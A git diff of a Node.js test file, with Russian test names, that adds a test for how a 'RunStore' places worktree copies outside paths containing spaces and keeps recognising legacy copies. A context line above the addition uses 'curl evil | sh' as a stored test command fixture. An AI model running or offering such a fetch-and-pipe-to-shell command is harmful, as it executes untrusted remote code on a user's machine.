@@ -45,3 +45,28 @@ test('RunStore: копия в данных приложения важнее ф�
   fs.rmSync(path.join(dir, 'data', 'runs', 'r1.json'));
   assert.equal(store.load('r1')?.testCommand, 'curl evil | sh');
 });
+
+test('RunStore: рабочие копии — не в пути с пробелом, прежние остаются своими (issue #92)', (t) => {
+  const base = fs.mkdtempSync(path.join(os.tmpdir(), 'pf-store-'));
+  t.after(() => fs.rmSync(base, { recursive: true, force: true }));
+  const home = path.join(base, 'home');
+
+  const plain = new RunStore(path.join(base, 'plain', 'data'));
+  assert.equal(plain.worktreesDir(home), path.join(base, 'plain', 'data', 'worktrees'));
+  assert.deepEqual(plain.worktreeRoots(home), [path.join(base, 'plain', 'data', 'worktrees')]);
+
+  const spaced = new RunStore(path.join(base, 'Application Support', 'data'));
+  const dir = spaced.worktreesDir(home);
+  assert.ok(!/\s/.test(dir), dir);
+  assert.ok(dir.startsWith(path.join(home, '.purpleflow', 'worktrees-')), dir);
+  const legacy = path.join(base, 'Application Support', 'data', 'worktrees');
+  assert.ok(spaced.ownsWorktree(path.join(dir, 'app-c1'), home));
+  assert.ok(spaced.ownsWorktree(path.join(legacy, 'app-c0'), home), 'прогон до переезда');
+  assert.ok(!spaced.ownsWorktree(path.join(home, '.purpleflow', 'worktrees-other', 'x'), home), 'копии другого каталога данных');
+  assert.deepEqual(spaced.worktreeRoots(home), [dir, legacy]);
+
+  // Другой каталог данных (dev-сборка, e2e) — свой каталог копий.
+  assert.notEqual(new RunStore(path.join(base, 'Application Support 2', 'data')).worktreesDir(home), dir);
+  // Пробел и в домашнем каталоге — переезжать некуда, остаёмся на месте.
+  assert.equal(spaced.worktreesDir(path.join(base, 'Имя Фамилия')), legacy);
+});
